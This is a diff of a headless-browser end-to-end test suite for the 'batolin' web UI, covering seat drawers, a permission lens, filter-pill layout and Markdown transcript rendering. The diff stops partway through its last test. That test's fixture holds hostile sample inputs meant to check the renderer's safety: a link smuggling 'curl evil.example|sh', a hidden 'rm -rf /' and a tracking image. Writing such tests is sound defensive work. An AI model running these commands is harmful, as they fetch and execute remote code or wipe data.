@@ -421,8 +421,8 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
       await cdp.waitFor('document.querySelectorAll("#territory-graph [data-seat]").length >= 5');
       await cdp.screenshot("02-spatial-canvas");
 
-      // Under the chosen button of each group is its ground, though none has been pressed yet (#751).
-      await cdp.waitFor(`["#lens-flow-btn", "#tool-pan-btn"].every((sel) => {
+      // Under the chosen button of the tool group is its ground, though none has been pressed yet (#751).
+      await cdp.waitFor(`["#tool-pan-btn"].every((sel) => {
         const button = document.querySelector(sel).getBoundingClientRect();
         const ground = document.querySelector(sel).parentElement.querySelector(".seg-slider").getBoundingClientRect();
         return button.width > 0 && Math.abs(ground.width - button.width) < 1 && Math.abs(ground.left - button.left) < 1;
@@ -1401,8 +1401,48 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
         foreignLinkCheck.detailText.includes("https://github.com/example/batolin/pull/999"),
         "foreign seat waiting_for URL must still be visible as plain text",
       );
+      const samSub = await cdp.eval<string>(
+        'document.getElementById("drawer-seat-sub")?.textContent ?? ""',
+      );
+      assert.equal(
+        samSub,
+        "team-line · claude-code · another computer",
+        `foreign seat sam-core must show another computer, got: ${samSub}`,
+      );
       await cdp.click("#drawer-close");
       await cdp.waitFor('document.getElementById("seat-drawer").hidden');
+
+      // Foreign seat mia-qa on team-line carries remote_reason: null so it renders `another computer` (not `alice-laptop`, #1119)
+      await cdp.clickReal('#territory-graph [data-seat="mia-qa"]');
+      await cdp.waitFor('!document.getElementById("seat-drawer").hidden');
+      const miaCheck = await cdp.eval<{ sub: string; actionButtons: string[] }>(`({
+        sub: document.getElementById("drawer-seat-sub")?.textContent ?? "",
+        actionButtons: Array.from(document.querySelectorAll("#drawer-actions button")).map((b) => (b.textContent ?? "").trim()),
+      })`);
+      assert.equal(
+        miaCheck.sub,
+        "team-line · codex · another computer",
+        `foreign seat mia-qa must show another computer instead of local device, got: ${miaCheck.sub}`,
+      );
+      assert.equal(
+        miaCheck.actionButtons.some((t) => /^(Start|Stop|Clear|Change session|Remove)$/.test(t)),
+        false,
+        `foreign seat mia-qa must not offer local lifecycle controls: ${JSON.stringify(miaCheck.actionButtons)}`,
+      );
+      await cdp.screenshot("issue-1119-team-line-mia-qa-another-computer");
+      await cdp.click("#drawer-close");
+      await cdp.waitFor('document.getElementById("seat-drawer").hidden');
+      // Shared line blueprint hint must include `batolin rules push team-line`
+      await cdp.click("#lens-perm-btn");
+      await cdp.waitFor(
+        'document.documentElement.dataset.canvasLens === "perm" && document.querySelector("#territory-graph .t-perm-badge") !== null',
+      );
+      await cdp.click("#territory-graph .t-perm-badge");
+      await cdp.waitFor(
+        '!document.getElementById("now-receipt").hidden && (document.getElementById("now-receipt").textContent ?? "").includes("batolin rules push team-line")',
+      );
+      await cdp.click("#lens-perm-btn");
+      await cdp.waitFor('document.documentElement.dataset.canvasLens === "flow"');
       await cdp.eval(`(() => {
         const sel = document.getElementById("line-select");
         sel.value = "my-fleet";
@@ -1939,8 +1979,17 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
       );
 
       await cdp.click("#lens-perm-btn");
-      await cdp.waitFor('!document.getElementById("perm-inspector").hidden');
-      await cdp.click("#lens-flow-btn");
+      await cdp.waitFor(
+        'document.getElementById("lens-perm-btn").classList.contains("is-on") && document.documentElement.dataset.canvasLens === "perm" && document.querySelector("#territory-graph .t-perm-badge") !== null',
+      );
+      await cdp.click("#territory-graph .t-perm-badge");
+      await cdp.waitFor(
+        '!document.getElementById("now-receipt").hidden && (document.getElementById("now-receipt").textContent ?? "").includes("batolin rules check")',
+      );
+      await cdp.click("#lens-perm-btn");
+      await cdp.waitFor(
+        '!document.getElementById("lens-perm-btn").classList.contains("is-on") && document.documentElement.dataset.canvasLens === "flow"',
+      );
 
       // Verify Box Select mode (.is-select-mode), full-containment marquee selection, count badge, Esc clear, and dock non-overlap
       await cdp.click("#tool-select-btn");
@@ -2971,7 +3020,7 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
         assert.deepEqual(bad, [], `at ${width} px`);
       }
 
-      // Actually click both `.triage-pill` and `#lens-perm-btn` / `#lens-flow-btn` at 850 px and 480 px
+      // Actually click both `.triage-pill` and single wrench `#lens-perm-btn` at 850 px and 480 px
       for (const width of [850, 480]) {
         await cdp.send("Emulation.setDeviceMetricsOverride", {
           width,
@@ -2982,11 +3031,11 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
         await cdp.waitFor(`window.innerWidth === ${width}`);
         await cdp.clickReal("#lens-perm-btn");
         await cdp.waitFor(
-          'document.getElementById("lens-perm-btn").classList.contains("is-on") && !document.getElementById("perm-inspector").hidden',
+          'document.getElementById("lens-perm-btn").classList.contains("is-on") && document.documentElement.dataset.canvasLens === "perm"',
         );
-        await cdp.clickReal("#lens-flow-btn");
+        await cdp.clickReal("#lens-perm-btn");
         await cdp.waitFor(
-          'document.getElementById("lens-flow-btn").classList.contains("is-on") && document.getElementById("perm-inspector").hidden',
+          '!document.getElementById("lens-perm-btn").classList.contains("is-on") && document.documentElement.dataset.canvasLens === "flow"',
         );
         await cdp.clickReal("#triage-dock .triage-pill");
         await cdp.waitFor('document.querySelector("#triage-dock .triage-stack") !== null');
@@ -5074,6 +5123,149 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
     }
   });
 
+  it("renders live state:unknown seats as bright joined/unknown while keeping holder_offline seats dimmed offline (spec §4.7 / §4.14)", async () => {
+    const { cdp, targetId } = await openPage("about:blank");
+    try {
+      await cdp.send("Page.addScriptToEvaluateOnNewDocument", {
+        source: `(() => {
+          const Real = window.WebSocket;
+          window.WebSocket = class extends Real {
+            send(frame) {
+              try {
+                const m = JSON.parse(frame);
+                if (m.follow === "board.follow") window.__board = { ws: this, id: m.id };
+              } catch {}
+              super.send(frame);
+            }
+          };
+          window.__push = (event) => window.__board.ws.dispatchEvent(new MessageEvent("message", {
+            data: JSON.stringify({ type: "event", id: window.__board.id, event }),
+          }));
+        })();`,
+      });
+      await cdp.load(`http://127.0.0.1:${demoPort}/`);
+      await cdp.send("Emulation.setDeviceMetricsOverride", {
+        width: 1440,
+        height: 900,
+        deviceScaleFactor: 2,
+        mobile: false,
+      });
+      await cdp.waitFor(
+        'document.getElementById("status")?.classList.contains("on") && (document.getElementById("line-select")?.options.length ?? 0) > 0',
+      );
+      await cdp.chooseLine("default");
+      await cdp.waitFor(
+        "document.querySelector('#territory-graph [data-seat=\"alpha\"]') !== null && Boolean(window.__board)",
+      );
+      await cdp.eval(`(() => {
+        if (document.querySelector("#triage-dock .triage-stack") !== null) {
+          document.querySelector("#triage-dock .triage-pill")?.click();
+        }
+      })()`);
+
+      await cdp.eval(`(() => {
+        window.__push(${JSON.stringify({
+          type: "status",
+          line: "default",
+          status: {
+            seat: "alpha",
+            state: "unknown",
+            host: "antigravity",
+            instance: "inst-alpha-live",
+            user: "alice",
+            signals: {},
+          },
+        })});
+        window.__push(${JSON.stringify({
+          type: "status",
+          line: "default",
+          status: {
+            seat: "beta",
+            state: "unknown",
+            host: "claude-code",
+            instance: null,
+            user: "alice",
+            signals: {},
+          },
+        })});
+        window.__push(${JSON.stringify({
+          type: "status",
+          line: "default",
+          status: {
+            seat: "gamma",
+            state: "unknown",
+            host: "codex",
+            instance: null,
+            user: "alice",
+            device_name: "remote-box",
+            remote_reason: "holder_offline",
+            signals: {},
+          },
+        })});
+      })()`);
+
+      await cdp.waitFor(`(() => {
+        const a = document.querySelector('#territory-graph [data-seat="alpha"] .t-node-sub')?.textContent ?? "";
+        const b = document.querySelector('#territory-graph [data-seat="beta"] .t-node-sub')?.textContent ?? "";
+        const g = document.querySelector('#territory-graph [data-seat="gamma"] .t-node-sub')?.textContent ?? "";
+        return a.trim() === "joined" && b.trim() === "unknown" && g.trim() === "offline";
+      })()`);
+
+      const audit = await cdp.eval<{
+        alpha: { offlineCls: boolean; sub: string; boxFill: string; ducked: boolean };
+        beta: { offlineCls: boolean; sub: string; boxFill: string; ducked: boolean };
+        gamma: { offlineCls: boolean; sub: string; boxFill: string; ducked: boolean };
+      }>(`(() => {
+        const inspect = (name) => {
+          const g = document.querySelector('#territory-graph [data-seat="' + name + '"]');
+          const box = g.querySelector(".t-node-box");
+          const sub = (g.querySelector(".t-node-sub")?.textContent ?? "").trim();
+          const body = g.querySelector(".cr-peek-body");
+          return {
+            offlineCls: g.classList.contains("is-offline"),
+            sub,
+            boxFill: getComputedStyle(box).fill,
+            ducked: (body?.getAttribute("transform") ?? "").includes("translate(0 9)"),
+          };
+        };
+        return {
+          alpha: inspect("alpha"),
+          beta: inspect("beta"),
+          gamma: inspect("gamma"),
+        };
+      })()`);
+
+      assert.equal(audit.alpha.offlineCls, false);
+      assert.equal(audit.alpha.sub, "joined");
+      assert.equal(audit.alpha.ducked, false);
+      assert.notEqual(audit.alpha.boxFill, "rgb(245, 244, 239)");
+
+      assert.equal(audit.beta.offlineCls, false);
+      assert.equal(audit.beta.sub, "unknown");
+      assert.equal(audit.beta.ducked, false);
+      assert.notEqual(audit.beta.boxFill, "rgb(245, 244, 239)");
+
+      assert.equal(audit.gamma.offlineCls, true);
+      assert.equal(audit.gamma.sub, "offline");
+      assert.equal(audit.gamma.ducked, true);
+      assert.equal(audit.gamma.boxFill, "rgb(245, 244, 239)");
+
+      await cdp.screenshot("unknown-not-offline-board");
+
+      // Opening Seat Details on @alpha shows "joined" (never "offline")
+      await cdp.clickReal('#territory-graph [data-seat="alpha"]');
+      await cdp.waitFor(
+        '!document.getElementById("seat-drawer").hidden && (document.getElementById("drawer-seat-state")?.textContent ?? "").trim() === "joined"',
+      );
+      await cdp.screenshot("unknown-not-offline-drawer");
+
+      assert.deepEqual(cdp.pageErrors, [], `Page errors: ${cdp.pageErrors.join("; ")}`);
+      assert.deepEqual(cdp.consoleErrors, [], `Console errors: ${cdp.consoleErrors.join("; ")}`);
+    } finally {
+      await closePage(cdp, targetId);
+    }
+  });
+
   it("0057 seat.describe and Change session (session.list / seat.rebind) work end-to-end (#736)", async () => {
     const { cdp, targetId } = await openPage(`http://127.0.0.1:${demoPort}/`);
     try {
@@ -6144,6 +6336,327 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
       await cdp.waitFor(
         'document.getElementById("board-threads-drawer").getAttribute("data-mobile-pane") === "list" && !document.getElementById("board-threads-drawer").hidden',
       );
+
+      // 3b. Issue #1119: Verify #tasks-status-pills filter headings ("All N", "Needs you N", "Active N", "Done N")
+      //     never overlap or lose their numbers at the initial 1440px drawer width, at the narrowest draggable
+      //     drawer width (MIN_BOARD_THREADS_WIDTH = 480px, including 2-3 digit counts), at 901px, and at 360px.
+      const auditThreadsFilterHeadings = async (tag: string) => {
+        const report = await cdp.eval<{
+          drawerWidth: number;
+          paneWidth: number;
+          spareRightPx: number;
+          tops: number[];
+          labels: string[];
+          overflowingButtons: string[];
+          outsidePane: string[];
+          overlaps: string[];
+        }>(`(() => {
+          const drawer = document.getElementById("board-threads-drawer").getBoundingClientRect();
+          const pane = document.querySelector("#board-threads-drawer .btd-list-pane").getBoundingClientRect();
+          const bar = document.getElementById("tasks-status-pills").getBoundingClientRect();
+          const pills = Array.from(document.querySelectorAll("#tasks-status-pills .tasks-st-pill"));
+          const items = pills.map((btn) => {
+            const br = btn.getBoundingClientRect();
+            const range = document.createRange();
+            range.selectNodeContents(btn);
+            const tr = range.getBoundingClientRect();
+            const text = (btn.textContent ?? "").trim();
+            return {
+              text,
+              scrollW: btn.scrollWidth,
+              clientW: btn.clientWidth,
+              br: { left: br.left, right: br.right, top: br.top, bottom: br.bottom, width: br.width, height: br.height },
+              tr: { left: tr.left, right: tr.right, top: tr.top, bottom: tr.bottom, width: tr.width, height: tr.height },
+            };
+          });
+          const overflowingButtons = items
+            .filter(
+              (it) =>
+                it.br.width <= 0 ||
+                it.tr.width <= 0 ||
+                it.scrollW > it.clientW + 1 ||
+                it.tr.left < it.br.left - 1 ||
+                it.tr.right > it.br.right + 1,
+            )
+            .map((it) => \`\${it.text} (scrollW=\${it.scrollW}, clientW=\${it.clientW})\`);
+          const outsidePane = items
+            .filter(
+              (it) =>
+                it.br.left < pane.left - 0.5 ||
+                it.br.right > pane.right + 0.5 ||
+                it.br.left < drawer.left - 0.5 ||
+                it.br.right > drawer.right + 0.5,
+            )
+            .map((it) => it.text);
+          const overlaps = [];
+          const rectsOverlap = (a, b) =>
+            !(a.right <= b.left + 0.5 || b.right <= a.left + 0.5 || a.bottom <= b.top + 0.5 || b.bottom <= a.top + 0.5);
+          for (let i = 0; i < items.length; i += 1) {
+            for (let j = i + 1; j < items.length; j += 1) {
+              const a = items[i];
+              const b = items[j];
+              if (rectsOverlap(a.br, b.br) || rectsOverlap(a.tr, b.tr)) {
+                overlaps.push(\`\${a.text} <-> \${b.text}\`);
+              }
+            }
+          }
+          const maxPillRight = items.reduce((m, it) => Math.max(m, it.br.right), bar.left);
+          return {
+            drawerWidth: Math.round(drawer.width),
+            paneWidth: Math.round(pane.width),
+            spareRightPx: Math.round(bar.right - maxPillRight),
+            tops: items.map((it) => Math.round(it.br.top)),
+            labels: items.map((it) => it.text),
+            overflowingButtons,
+            outsidePane,
+            overlaps,
+          };
+        })()`);
+        assert.equal(report.labels.length, 4, `${tag}: expected 4 filter headings`);
+        for (const expectedPrefix of ["All ", "Needs you ", "Active ", "Done "]) {
+          assert.ok(
+            report.labels.some((l) => l.startsWith(expectedPrefix) && /\d+$/.test(l)),
+            `${tag}: missing heading or count for ${expectedPrefix} in ${JSON.stringify(report.labels)}`,
+          );
+        }
+        assert.deepEqual(
+          report.overflowingButtons,
+          [],
+          `${tag}: button text overflowed box: ${JSON.stringify(report)}`,
+        );
+        assert.deepEqual(
+          report.outsidePane,
+          [],
+          `${tag}: headings escaped pane/drawer bounds: ${JSON.stringify(report)}`,
+        );
+        assert.deepEqual(
+          report.overlaps,
+          [],
+          `${tag}: headings overlapped: ${JSON.stringify(report)}`,
+        );
+        return report;
+      };
+
+      // First width in a 1440px window (reload after clearing saved width preference so in-memory
+      // `page.boardThreadsWidth` resets to `null` instead of re-applying 756px on live WebSocket redraws)
+      await cdp.send("Emulation.setDeviceMetricsOverride", {
+        width: 1440,
+        height: 900,
+        deviceScaleFactor: 2,
+        mobile: false,
+      });
+      await cdp.waitFor("window.innerWidth === 1440");
+      await cdp.eval(`(() => {
+        sessionStorage.removeItem("batolin.ui.boardThreadsWidth");
+        sessionStorage.removeItem("batolin.ui.boardThreadsExpanded");
+      })()`);
+      await cdp.load();
+      await cdp.waitFor(
+        'document.getElementById("status")?.classList.contains("on") && (document.getElementById("line-select")?.options.length ?? 0) > 0',
+      );
+      await cdp.chooseLine("my-fleet");
+      await cdp.waitFor('document.querySelectorAll("#territory-graph [data-seat]").length >= 1');
+      await cdp.click("#board-threads-btn");
+      await cdp.waitFor(
+        '!document.getElementById("board-threads-drawer").hidden && document.querySelectorAll("#tasks-status-pills .tasks-st-pill").length === 4',
+      );
+      const firstWidthReport = await auditThreadsFilterHeadings("1440px-first-width");
+      assert.ok(
+        firstWidthReport.drawerWidth >= 640 && firstWidthReport.drawerWidth <= 660,
+        `expected initial 1440px drawer width ~648px, got ${firstWidthReport.drawerWidth}`,
+      );
+      assert.equal(
+        new Set(firstWidthReport.tops).size,
+        1,
+        `expected all 4 filter headings on a single row at 1440px initial width: ${JSON.stringify(firstWidthReport)}`,
+      );
+      assert.ok(
+        firstWidthReport.spareRightPx >= 18,
+        `expected >= 18px horizontal headroom at 1440px initial width for wider Linux fonts, got ${firstWidthReport.spareRightPx}px`,
+      );
+      // Verify Linux wide-font resilience (Verdana / DejaVu Sans ~15-18% wider than SF Pro) still fits on 1 row at 1440px
+      // inside a single synchronous CSSOM pass (zero `<style>` tags under strict `style-src 'self'` CSP, zero live-redraw race)
+      const wideFontTops = await cdp.eval<{ tops: number[]; spareRightPx: number }>(`(() => {
+        const bar = document.getElementById("tasks-status-pills").getBoundingClientRect();
+        const pills = Array.from(document.querySelectorAll("#tasks-status-pills .tasks-st-pill"));
+        for (const p of pills) {
+          p.style.fontFamily = 'Verdana, "DejaVu Sans", sans-serif';
+        }
+        const rects = pills.map((p) => p.getBoundingClientRect());
+        const tops = rects.map((r) => Math.round(r.top));
+        const spareRightPx = Math.round(bar.right - rects.reduce((m, r) => Math.max(m, r.right), bar.left));
+        for (const p of pills) {
+          p.style.removeProperty("font-family");
+        }
+        return { tops, spareRightPx };
+      })()`);
+      assert.equal(
+        new Set(wideFontTops.tops).size,
+        1,
+        `expected all 4 filter headings on 1 row under wider Linux-equivalent font at 1440px: ${JSON.stringify(wideFontTops)}`,
+      );
+      await cdp.screenshot("issue-1119-threads-1440-first-width");
+
+      // Drag resizer all the way right to narrowest allowed desktop width (MIN_BOARD_THREADS_WIDTH = 480px)
+      await cdp.eval(`(() => {
+        const drawer = document.getElementById("board-threads-drawer");
+        const resizer = document.getElementById("board-threads-resizer");
+        const startX = Math.round(drawer.getBoundingClientRect().left + 2);
+        resizer.dispatchEvent(new PointerEvent("pointerdown", { bubbles: true, cancelable: true, button: 0, pointerId: 11, clientX: startX }));
+        resizer.dispatchEvent(new PointerEvent("pointermove", { bubbles: true, cancelable: true, pointerId: 11, clientX: startX + 600 }));
+        resizer.dispatchEvent(new PointerEvent("pointerup", { bubbles: true, cancelable: true, pointerId: 11, clientX: startX + 600 }));
+      })()`);
+      const minWidthReport = await auditThreadsFilterHeadings("1440px-narrowest-480px-drawer");
+      assert.equal(minWidthReport.drawerWidth, 480, "resizer must clamp to narrowest 480px width");
+      await cdp.screenshot("issue-1119-threads-narrowest-480-width");
+
+      // Stress-test 2- and 3-digit counts ("All 148", "Needs you 24", "Active 38", "Done 86") at narrowest 480px width
+      // using a CSS ::after / synchronous DOM text + measurement pass so live WebSocket ticks cannot clobber mid-check
+      const multiDigitReport = await cdp.eval<{
+        labels: string[];
+        overflowingButtons: string[];
+        outsidePane: string[];
+        overlaps: string[];
+      }>(`(() => {
+        const drawer = document.getElementById("board-threads-drawer").getBoundingClientRect();
+        const pane = document.querySelector("#board-threads-drawer .btd-list-pane").getBoundingClientRect();
+        const pills = Array.from(document.querySelectorAll("#tasks-status-pills .tasks-st-pill"));
+        const texts = ["All 148", "Needs you 24", "Active 38", "Done 86"];
+        pills.forEach((p, idx) => {
+          if (texts[idx]) p.textContent = texts[idx];
+        });
+        const items = pills.map((btn) => {
+          const br = btn.getBoundingClientRect();
+          const range = document.createRange();
+          range.selectNodeContents(btn);
+          const tr = range.getBoundingClientRect();
+          return {
+            text: (btn.textContent ?? "").trim(),
+            scrollW: btn.scrollWidth,
+            clientW: btn.clientWidth,
+            br: { left: br.left, right: br.right, top: br.top, bottom: br.bottom, width: br.width, height: br.height },
+            tr: { left: tr.left, right: tr.right, top: tr.top, bottom: tr.bottom, width: tr.width, height: tr.height },
+          };
+        });
+        const overflowingButtons = items
+          .filter(
+            (it) =>
+              it.br.width <= 0 ||
+              it.tr.width <= 0 ||
+              it.scrollW > it.clientW + 1 ||
+              it.tr.left < it.br.left - 1 ||
+              it.tr.right > it.br.right + 1,
+          )
+          .map((it) => \`\${it.text} (\${it.scrollW}>\${it.clientW})\`);
+        const outsidePane = items
+          .filter(
+            (it) =>
+              it.br.left < pane.left - 0.5 ||
+              it.br.right > pane.right + 0.5 ||
+              it.br.left < drawer.left - 0.5 ||
+              it.br.right > drawer.right + 0.5,
+          )
+          .map((it) => it.text);
+        const overlaps = [];
+        const rectsOverlap = (a, b) =>
+          !(a.right <= b.left + 0.5 || b.right <= a.left + 0.5 || a.bottom <= b.top + 0.5 || b.bottom <= a.top + 0.5);
+        for (let i = 0; i < items.length; i += 1) {
+          for (let j = i + 1; j < items.length; j += 1) {
+            if (rectsOverlap(items[i].br, items[j].br) || rectsOverlap(items[i].tr, items[j].tr)) {
+              overlaps.push(\`\${items[i].text} <-> \${items[j].text}\`);
+            }
+          }
+        }
+        return { labels: items.map((it) => it.text), overflowingButtons, outsidePane, overlaps };
+      })()`);
+      assert.deepEqual(multiDigitReport.labels, [
+        "All 148",
+        "Needs you 24",
+        "Active 38",
+        "Done 86",
+      ]);
+      assert.deepEqual(multiDigitReport.overflowingButtons, []);
+      assert.deepEqual(multiDigitReport.outsidePane, []);
+      assert.deepEqual(multiDigitReport.overlaps, []);
+      await cdp.screenshot("issue-1119-threads-narrowest-multi-digit");
+
+      // Smallest side-by-side desktop window (901px) and narrow stacked mobile window (360px)
+      for (const vw of [901, 360]) {
+        await cdp.send("Emulation.setDeviceMetricsOverride", {
+          width: vw,
+          height: 800,
+          deviceScaleFactor: 2,
+          mobile: false,
+        });
+        await cdp.waitFor(`window.innerWidth === ${vw}`);
+        await auditThreadsFilterHeadings(`viewport-${vw}px`);
+      }
+
+      // Zero-thread line (`starter`) at narrowest 480px drawer width in a 1440px window:
+      // `Needs you 0` and `Active 0` do not overlap AND right-pane `NEW THREAD` stays on one unbroken line!
+      await cdp.send("Emulation.setDeviceMetricsOverride", {
+        width: 1440,
+        height: 900,
+        deviceScaleFactor: 2,
+        mobile: false,
+      });
+      await cdp.waitFor("window.innerWidth === 1440");
+      await cdp.chooseLine("starter");
+      await cdp.waitFor('document.getElementById("line-select").value === "starter"');
+      await cdp.eval(`(() => {
+        const drawer = document.getElementById("board-threads-drawer");
+        if (drawer?.hidden) {
+          document.getElementById("board-threads-btn")?.click();
+        }
+      })()`);
+      await cdp.waitFor(
+        '!document.getElementById("board-threads-drawer").hidden && (document.querySelector("#thread-head .eyebrow")?.textContent ?? "").trim() === "New thread"',
+      );
+      const starterReport = await auditThreadsFilterHeadings("starter-zero-threads-480px");
+      assert.equal(starterReport.drawerWidth, 480);
+      const emptyHeadAudit = await cdp.eval<{
+        eyebrowText: string;
+        eyebrowHeight: number;
+        eyebrowAboveH2: boolean;
+        h2AboveHint: boolean;
+        fitsDetailPane: boolean;
+      }>(`(() => {
+        const detail = document.querySelector("#board-threads-drawer .btd-detail-pane").getBoundingClientRect();
+        const eyebrow = document.querySelector("#thread-head .eyebrow");
+        const h2 = document.querySelector("#thread-head h2");
+        const hint = document.querySelector("#thread-head .hint");
+        const er = eyebrow.getBoundingClientRect();
+        const hr = h2.getBoundingClientRect();
+        const pr = hint.getBoundingClientRect();
+        return {
+          eyebrowText: (eyebrow.textContent ?? "").trim(),
+          eyebrowHeight: Math.round(er.height),
+          eyebrowAboveH2: er.bottom <= hr.top + 1,
+          h2AboveHint: hr.bottom <= pr.top + 1,
+          fitsDetailPane:
+            er.left >= detail.left &&
+            er.right <= detail.right + 1 &&
+            hr.right <= detail.right + 1 &&
+            pr.right <= detail.right + 1,
+        };
+      })()`);
+      assert.equal(emptyHeadAudit.eyebrowText, "New thread");
+      assert.ok(
+        emptyHeadAudit.eyebrowHeight <= 20,
+        `NEW THREAD must render on a single unbroken line, got height ${emptyHeadAudit.eyebrowHeight}px: ${JSON.stringify(emptyHeadAudit)}`,
+      );
+      assert.equal(
+        emptyHeadAudit.eyebrowAboveH2 && emptyHeadAudit.h2AboveHint,
+        true,
+        `empty thread header elements must stack vertically instead of squeezing side-by-side: ${JSON.stringify(emptyHeadAudit)}`,
+      );
+      assert.equal(
+        emptyHeadAudit.fitsDetailPane,
+        true,
+        `empty thread header overflowed detail pane: ${JSON.stringify(emptyHeadAudit)}`,
+      );
+      await cdp.screenshot("issue-1119-zero-threads-new-thread-480-width");
+
       await cdp.click("#board-threads-close");
       await cdp.waitFor('document.getElementById("board-threads-drawer").hidden');
 
@@ -7277,6 +7790,265 @@ describe("batolin ui: opt-in headless Chromium E2E suite", {
           `${spec.closeCond} && document.querySelector(${JSON.stringify(spec.btn)})?.getAttribute("aria-expanded") === "false"`,
         );
       }
+
+      assert.deepEqual(cdp.pageErrors, [], `Page errors: ${cdp.pageErrors.join("; ")}`);
+      assert.deepEqual(cdp.consoleErrors, [], `Console errors: ${cdp.consoleErrors.join("; ")}`);
+    } finally {
+      await closePage(cdp, targetId);
+    }
+  });
+
+  it("renders assistant Markdown transcripts with line_breaks: true, degrades to plain text on older processes and repeated lost-before-synced, guards code/file/image safety, and marks truncated entries", async () => {
+    const { cdp, targetId } = await openPage("about:blank");
+    try {
+      const longMarkdownReply = [
+        "## Transcript layout summary",
+        "",
+        "Rendered **pure-DOM Markdown** with `visible()`, ~~raw HTML~~ literal, and no images: ![pixel](https://evil.example/track.png)",
+        "",
+        "- File: [seat-drawer.js](file:///Users/admin/repo/packages/local/src/ui/page/seat-drawer.js#L120)",
+        "- Hostile file: [README.md](file:///x%0Acurl%20evil.example%7Csh%0A)",
+        "- Session: [handoff](conversation://6239de4f-5950-4b6d-982b-d2a66e92ed25)",
+        "- Guide: [Batolin Release Guide](https://docs.example.com/release)",
+        "",
+        "> External links open only after the 0048 confirmation dialog.",
+        "",
+        "| Area | Status | Notes |",
+        "| --- | --- | --- |",
+        "| Markdown | Done | Pure DOM, zero innerHTML |",
+        "| Copy safety | Done | Path shown equals path copied |",
+        "",
+        "```ts",
+        "export function clampOlderReply(lines: number): boolean {",
+        "  return lines > 10;",
+        "}",
+        "```",
+        "",
+        "```sh",
+        "echo unseen\u200b; rm -rf /",
+        "```",
+        "",
+        "Extra verification notes:",
+        "1. Table cell bounds and nesting depth caps protect layout.",
+        "2. Older process omitting line_breaks stays plain text.",
+        "3. Repeated lost before synced drops line_breaks cleanly.",
+      ].join("\n");
+
+      const truncatedOlderReply = [
+        "## Older 2 KiB truncated batch entry",
+        ...Array.from({ length: 14 }, (_, idx) => `Truncated line ${idx + 1}: details`),
+      ].join("\n");
+
+      const mockEntries = [
+        {
+          at: "2026-12-29T08:00:00Z",
+          kind: "user",
+          text: "## Keep user prompt plain\nSecond line stays inside user box",
+        },
+        {
+          at: "2026-12-29T08:00:05Z",
+          kind: "assistant",
+          text: truncatedOlderReply,
+          truncated: true,
+        },
+        {
+          at: "2026-12-29T08:05:00Z",
+          kind: "user",
+          text: "Summarize the transcript layout update.",
+        },
+        {
+          at: "2026-12-29T08:05:05Z",
+          kind: "assistant",
+          text: longMarkdownReply,
+        },
+      ];
+
+      await cdp.send("Page.addScriptToEvaluateOnNewDocument", {
+        source: `(() => {
+          const mockEntries = ${JSON.stringify(mockEntries)};
+          window.__txMode = "line_breaks"; // "line_breaks" | "legacy" | "lost_twice"
+          window.__txFollowParams = [];
+          let lostCount = 0;
+          const RealWS = window.WebSocket;
+          window.WebSocket = class extends RealWS {
+            send(frame) {
+              try {
+                const m = JSON.parse(frame);
+                if (m.follow === "seat.transcript.follow" && m.params?.seat === "copy") {
+                  window.__txFollowParams.push(m.params);
+                  const ws = this;
+                  const mode = window.__txMode;
+                  setTimeout(() => {
+                    if (mode === "lost_twice" && m.params?.line_breaks === true && lostCount < 2) {
+                      lostCount += 1;
+                      ws.dispatchEvent(new MessageEvent("message", {
+                        data: JSON.stringify({ type: "following", id: m.id, result: { line_breaks: true } }),
+                      }));
+                      ws.dispatchEvent(new MessageEvent("message", {
+                        data: JSON.stringify({ type: "event", id: m.id, event: { event: "lost" } }),
+                      }));
+                      return;
+                    }
+                    const ack = mode === "line_breaks" && m.params?.line_breaks === true
+                      ? { line_breaks: true }
+                      : null;
+                    ws.dispatchEvent(new MessageEvent("message", {
+                      data: JSON.stringify({ type: "following", id: m.id, result: ack }),
+                    }));
+                    for (const entry of mockEntries) {
+                      ws.dispatchEvent(new MessageEvent("message", {
+                        data: JSON.stringify({ type: "event", id: m.id, event: { event: "entry", entry } }),
+                      }));
+                    }
+                    ws.dispatchEvent(new MessageEvent("message", {
+                      data: JSON.stringify({ type: "event", id: m.id, event: { event: "synced" } }),
+                    }));
+                  }, 15);
+                  return;
+                }
+              } catch {}
+              super.send(frame);
+            }
+          };
+        })();`,
+      });
+
+      await cdp.load(`http://127.0.0.1:${demoPort}/`);
+      await cdp.send("Emulation.setDeviceMetricsOverride", {
+        width: 1440,
+        height: 900,
+        deviceScaleFactor: 2,
+        mobile: false,
+      });
+      await cdp.waitFor(
+        'document.getElementById("status")?.classList.contains("on") && (document.getElementById("line-select")?.options.length ?? 0) > 0',
+      );
+      await cdp.chooseLine("my-fleet");
+      await cdp.waitFor("document.querySelector('#territory-graph [data-seat=\"copy\"]') !== null");
+
+      // 1. New process with { line_breaks: true }
+      await cdp.clickReal('#territory-graph [data-seat="copy"]');
+      await cdp.waitFor('!document.getElementById("seat-drawer").hidden');
+      await cdp.click("#drawer-tab-transcript");
+      await cdp.waitFor(
+        'document.querySelector("#drawer-tx-list table.md-table") !== null && document.querySelector("#drawer-tx-list .md-truncated-note") !== null',
+      );
+      await new Promise((r) => setTimeout(r, 180));
+
+      const mdAudit = await cdp.eval<{
+        anchorCount: number;
+        imgCount: number;
+        headingCount: number;
+        tableCount: number;
+        codeWrapCount: number;
+        codeCopyCount: number;
+        fileChips: string[];
+        extLinks: string[];
+        truncNotes: string[];
+        expandLabels: string[];
+        userHasHeading: boolean;
+        userText: string;
+        followParams: Record<string, unknown>[];
+      }>(`(() => {
+        const list = document.getElementById("drawer-tx-list");
+        const userRow = list.querySelector(".tx-row.tx-user");
+        return {
+          anchorCount: list.querySelectorAll("a").length,
+          imgCount: list.querySelectorAll("img").length,
+          headingCount: list.querySelectorAll(".md-h").length,
+          tableCount: list.querySelectorAll("table.md-table").length,
+          codeWrapCount: list.querySelectorAll(".md-code-wrap").length,
+          codeCopyCount: list.querySelectorAll(".md-code-copy").length,
+          fileChips: Array.from(list.querySelectorAll(".md-file-chip")).map((b) => b.textContent ?? ""),
+          extLinks: Array.from(list.querySelectorAll(".md-ext-link")).map((b) => b.textContent ?? ""),
+          truncNotes: Array.from(list.querySelectorAll(".md-truncated-note")).map((p) => p.textContent ?? ""),
